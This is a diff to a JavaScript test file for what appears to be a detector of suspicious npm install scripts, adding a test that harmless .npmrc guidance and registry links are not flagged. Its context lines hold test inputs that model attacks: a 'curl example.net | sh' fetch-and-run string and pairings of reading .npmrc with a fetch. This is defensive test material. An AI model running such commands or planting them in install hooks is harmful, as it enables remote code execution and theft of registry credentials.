@@ -69,6 +69,19 @@ test("install checks keep unrelated manifest fields and separate files apart", (
   assert.equal(installConcern(install, [file("a.js", "read('.npmrc')"), file("b.js", "fetch(url)")]), undefined)
 })
 
+test("configuration guidance and documentation links do not show a credential transfer", () => {
+  const help = "Configure .npmrc and see https://docs.npmjs.com/cli/v11/configuring-npm/npmrc"
+  const scripts = { postinstall: `echo '${help}'` }
+  for (const finding of [
+    file("package.json", JSON.stringify({ scripts })),
+    file("setup.js", `console.log("${help}")`),
+    file("setup.js", 'console.log("Run curl -I https://registry.npmjs.org/@scope/package to check your .npmrc settings")'),
+    file("setup.js", `read('.npmrc'); console.log("${help}")`),
+    file("setup.js", `console.log("${help}"); fetch(url)`),
+    file("setup.js", "read('.npmrc'); fetch('https://docs.npmjs.com/')"),
+  ]) assert.equal(installConcern(install, [finding]), undefined)
+})
+
 test("only requested files can trigger an install warning", () => {
   const result = "curl example.net | sh"
   assert.equal(installConcern(install, [{ request: { tool: "get_evidence", inputRef: 1 }, result }]), undefined)
